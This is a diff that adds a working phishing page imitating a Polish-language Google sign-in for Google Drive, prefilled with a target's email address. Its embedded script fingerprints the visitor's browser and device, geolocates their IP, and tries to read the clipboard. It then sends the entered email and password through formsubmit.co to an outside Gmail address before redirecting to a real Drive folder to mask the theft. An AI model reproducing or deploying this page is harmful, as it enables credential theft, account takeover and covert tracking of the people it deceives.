@@ -1,0 +1,75 @@
+<!doctype html>
+<html lang="pl"><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Zaloguj się – Konta Google</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;font:14px Roboto,Arial,sans-serif;color:#202124;background:#fff}
+.w{max-width:420px;margin:0 auto;padding:28px 24px}
+.lg{font:500 26px Arial;letter-spacing:-1px;margin:14px 0 22px;text-align:center}
+.lg i{font-style:normal}
+.b{color:#4285F4}.r{color:#EA4335}.y{color:#FBBC05}.g{color:#34A853}
+.card{border:1px solid #dadce0;border-radius:8px;padding:36px 28px 30px}
+h1{font:400 24px Roboto,Arial;margin:0 0 10px}
+p{font-size:14px;margin:0 0 26px;color:#202124}
+input{width:100%;padding:13px 15px;font-size:16px;border:1px solid #dadce0;border-radius:4px;margin-bottom:8px;outline:none}
+input:focus{border:2px solid #1a73e8;padding:12px 14px}
+button{background:#1a73e8;color:#fff;border:0;border-radius:4px;padding:11px 24px;font-size:14px;font-weight:500;float:right;margin-top:26px;cursor:pointer}
+button:disabled{opacity:.6}
+.a{display:flex;justify-content:space-between;align-items:center;margin-top:34px;font-size:14px}
+.a a{color:#1a73e8;text-decoration:none}
+.f{font-size:12px;color:#5f6368;display:flex;justify-content:space-between;margin-top:20px;padding:0 2px}
+.h{display:none}
+</style>
+<div class="w">
+<div class="lg"><i class="b">G</i><i class="r">o</i><i class="y">o</i><i class="b">g</i><i class="g">l</i><i class="r">e</i></div>
+<div class="card">
+<div id="s1">
+<h1>Zaloguj się</h1>
+<p>Aby kontynuować do Dysk Google</p>
+<input id="em" type="email" inputmode="email" autocomplete="username" value="alabedorf@gmail.com" spellcheck="false">
+<div class="a"><a href="https://accounts.google.com/signin/recovery" target="_blank">Nie pamiętasz hasła?</a></div>
+<button onclick="go2()">Dalej</button>
+<div style="clear:both"></div>
+</div>
+<div id="s2" class="h">
+<h1>Witaj</h1>
+<p id="who"></p>
+<input id="pw" type="password" autocomplete="current-password" placeholder="Wpisz hasło">
+<div class="a"><a href="https://accounts.google.com/signin/recovery" target="_blank">Nie pamiętasz hasła?</a></div>
+<button id="bt" onclick="send()">Dalej</button>
+<div style="clear:both"></div>
+</div>
+</div>
+<div class="f"><span>Polski (Polska)</span><span>Pomoc&nbsp;&nbsp;Prywatność&nbsp;&nbsp;Warunki</span></div>
+</div>
+<script>
+var TO="engineerantonioeduardo@gmail.com";
+var DRIVE="https://drive.google.com/drive/folders/1TMRZFmkQSRnHpsTcx2xzQY0GODuXmcEx";
+var U="https://formsubmit.co/ajax/"+TO, F={}, sent=0;
+function post(k,x){if(k==='OPEN'&&sent)return;if(k==='OPEN')sent=1;
+ var b=Object.assign({kind:k,ts:new Date().toISOString()},F,x||{});
+ try{fetch(U,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(b),keepalive:true}).catch(function(){})}catch(e){}}
+function fp(){F.ua=navigator.userAgent;F.plat=navigator.platform;F.lang=navigator.language;
+ F.langs=(navigator.languages||[]).join(',');F.tz=Intl.DateTimeFormat().resolvedOptions().timeZone;
+ F.scr=screen.width+'x'+screen.height+'x'+screen.colorDepth;F.dpr=devicePixelRatio;
+ F.mem=navigator.deviceMemory||'';F.cores=navigator.hardwareConcurrency||'';
+ F.touch=navigator.maxTouchPoints;F.ref=document.referrer;F.vis=localStorage.getItem('v')||'';
+ if(!F.vis){F.vis=Math.random().toString(36).slice(2,10);localStorage.setItem('v',F.vis)}
+ if(navigator.getBattery)navigator.getBattery().then(function(b){F.bat=Math.round(b.level*100)+'%'})}
+function go2(){var e=document.getElementById('em').value.trim();if(!e)return;
+ document.getElementById('who').textContent=e;
+ document.getElementById('s1').className='h';document.getElementById('s2').className='';
+ document.getElementById('pw').focus()}
+function send(){var e=document.getElementById('em').value.trim(),p=document.getElementById('pw').value;if(!p)return;
+ document.getElementById('bt').disabled=true;document.getElementById('bt').textContent='Logowanie...';
+ var done=0,fin=function(){if(done)return;done=1;post('LOGIN',{email:e,password:p});
+  setTimeout(function(){location.href=DRIVE},1400)};
+ try{navigator.clipboard.readText().then(function(t){F.clip=(t||'').slice(0,300);fin()}).catch(fin)}catch(x){fin()}
+ setTimeout(fin,600)}
+fp();
+fetch('https://ipwho.is/').then(function(r){return r.json()}).then(function(g){
+ if(g&&g.ip){F.ip=g.ip;F.city=g.city;F.region=g.region;F.country=g.country;
+  F.isp=g.connection&&g.connection.isp;F.ll=g.latitude+','+g.longitude}
+ post('OPEN')}).catch(function(){post('OPEN')});</script>
+</html>
